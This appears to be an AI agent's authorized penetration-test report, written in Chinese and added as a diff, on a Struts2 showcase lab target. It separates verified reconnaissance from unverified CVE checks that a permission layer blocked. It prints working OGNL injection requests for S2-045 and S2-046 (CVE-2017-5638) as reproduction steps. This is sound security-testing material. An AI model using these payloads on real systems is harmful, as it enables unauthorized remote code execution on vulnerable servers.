@@ -1,0 +1,102 @@
+预算已耗尽（explore 6/6，verify 0/6 未授予）。以下是结论。
+
+---
+
+# 授权渗透测试报告 — struts2:8080
+
+## 一、结论（分档）
+
+| 档位 | 结论 |
+| --- | --- |
+| **已验证** | 目标为 **Apache Struts2 Showcase（Fileupload sample）**，跑在 **Jetty 9.2.11.v20150529** 上，HTTP 200 可达，会话 Cookie `JSESSIONID` 正常下发；应用上下文在根路径 `/`；存在服务端 forward 到 `/struts2-showcase/pages/*.jsp` 的路由行为 |
+| **推断** | Struts2 版本**极可能是 2.3.30**（依据：① 根路径返回的就是 vulhub `struts2-2.3.30` 环境的标志性上传页；② 本地知识库 S2-045/S2-046 条目描述的启动环境与本目标页面、端口、Jetty 版本逐项吻合；③ Jetty 9.2.11 发布于 2015-05-29，与 Struts 2.3.30 同期）。**该版本号未从响应头或错误页中直接读出，未证实** |
+| **无法验证** | **全部漏洞项（含 CVE-2017-5638 / CVE-2013-2251 / CVE-2018-11776 及 Jetty 自身 CVE）** —— 原因：运行时**未授予 `verify` 能力**，`cve_check` 三次调用均被安全控制层拦截（见下方原始回执）。**不是"没发现漏洞"，是"没有执行过验证"** |
+
+## 二、技术栈与暴露面（已验证，有原始响应）
+
+**端口**
+```
+nmap: 1 个开放端口
+  8080/tcp  service=http  version="Jetty 9.2.11.v20150529"
+```
+
+**根路径 `GET /` → HTTP 200**
+```
+Server: Jetty(9.2.11.v20150529)
+Content-Type: text/html; charset=ISO-8859-1
+Set-Cookie: JSESSIONID=1a8ihyblk7rjpd7xm1xwo07na;Path=/
+Content-Length: 1077
+<title>Struts2 Showcase - Fileupload sample</title>
+<h1>Fileupload sample</h1>
+```
+
+**`GET /struts2-showcase/` → HTTP 404**
+```
+404 /struts2-showcase/pages/upload-success.jsp
+Problem accessing /struts2-showcase/pages/upload-success.jsp
+```
+说明：请求被服务端 forward 到 showcase 的结果页 JSP（该 JSP 不存在），暴露了 `pages/*.jsp` 的结果视图约定与 `/struts2-showcase/` 路由段。
+
+**暴露面清单**
+- HTTP 服务单端口：`8080/tcp`
+- Web 框架：Apache Struts2（showcase 官方示例工程，**含大量内置易受攻击的示例 action**）
+- Servlet 容器：Jetty 9.2.11.v20150529（2015 年发布，已 EOL）
+- 入口功能：文件上传表单（`Fileupload sample`）—— 这正是 S2-045/S2-046 的触发入口
+
+## 三、漏洞项：无法验证及原因
+
+对 `verify` 能力的三次调用均被拦截，原始回执：
+
+```
+[安全控制层拦截] CAPABILITY_NOT_GRANTED: 能力 verify 未授予（模式 cve_check.probe）；当前已授予：recon
+```
+（目标：`struts2:8080`，CVE：`CVE-2017-5638` / `CVE-2013-2251` / `CVE-2018-11776`，三次结果相同）
+
+因此以下项目状态一律为 **`NOT_EXECUTED`（未执行）**，不得读作"无漏洞"：
+
+| 项目 | CVE / 编号 | 状态 | 未执行原因 |
+| --- | --- | --- | --- |
+| S2-045 Content-Type OGNL 注入 | CVE-2017-5638 | NOT_EXECUTED | verify 未授予 |
+| S2-046 上传 filename OGNL 注入 | CVE-2017-5638 | NOT_EXECUTED | verify 未授予 |
+| S2-016 `redirect:`/`action:` OGNL | CVE-2013-2251 | NOT_EXECUTED | verify 未授予 |
+| S2-057 namespace OGNL | CVE-2018-11776 | NOT_EXECUTED | verify 未授予 |
+| S2-059 / S2-061 / S2-066 / S2-067 | CVE-2019-0230 / 2020-17530 / 2023-50164 / 2024-53677 | NOT_EXECUTED | verify 未授予 |
+| Jetty 9.2.11 自身 CVE 清单 | 多个 | NOT_EXECUTED | verify 未授予 |
+
+**未覆盖项**：漏洞验证全项；错误页/版本号直接指纹（explore 账 6/6 已耗尽，最后一次探测被 `PHASE_BUDGET_EXHAUSTED` 拦截）；回连类验证（callback 能力未授予，本次也未申请）。
+
+## 四、推断的风险等级（**未经验证，仅供参考，不作为结论**）
+
+若第三行的推断成立（Struts 2.3.30），则本目标落在 **S2-045/S2-046 影响区间 `2.3.5 – 2.3.31`** 内，且根路径就是 multipart 上传页 —— 这两条是**未授权远程代码执行**，CVSS 10.0 级。这是"高危"的**推断**，不是"已确认沦陷"。要把它变成结论，必须先授予 `verify` 能力。
+
+## 五、复现/验证步骤（**均未在本目标上执行**，取自本地知识库条目）
+
+**S2-045（CVE-2017-5638）** —— 在 `Content-Type` 头里注入 OGNL：
+```
+POST / HTTP/1.1
+Host: struts2:8080
+Content-Length: 0
+Content-Type: %{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('vulhub',233*233)}.multipart/form-data
+```
+判定：响应头出现 `vulhub: 54289`（233*233）→ RCE 成立。
+
+**S2-046（CVE-2017-5638）** —— 注入点改到 multipart 的 `filename`，需 `\x00` 截断，需原生 socket 发畸形包：
+```python
+q = b'''------WebKitFormBoundaryXd004BVJN9pBYBL2
+Content-Disposition: form-data; name="upload"; filename="%{#context['com.opensymphony.xwork2.dispatcher.HttpServletResponse'].addHeader('X-Test',233*233)}\x00b"
+Content-Type: text/plain
+
+foo
+------WebKitFormBoundaryXd004BVJN9pBYBL2--'''.replace(b'\n', b'\r\n')
+```
+判定：响应头出现 `X-Test: 54289` → RCE 成立。
+
+## 六、建议
+
+1. **授予 `verify` 能力**后重跑，重点先打 `CVE-2017-5638`（S2-045/046），本目标入口完全匹配，单次成本极低；
+2. 补一次错误页探测以**直接读出 Struts 版本**，把第三节的"推断"升级为"已验证"；
+3. 无论如何，`Fileupload sample` 与 `Jetty 9.2.11` 属于**不应出现在生产面**的组件，建议下线 showcase 并升级容器。
+
+---
+
+**账本**：explore 6/6（nmap×1、http_probe×3、knowledge×2，最后 1 次探测因配额被拦）｜verify 0/6（能力未授予，3 次尝试全被拒）｜callback 未授予、未申请。**测试范围**：仅 `struts2:8080`，未触碰授权外地址。
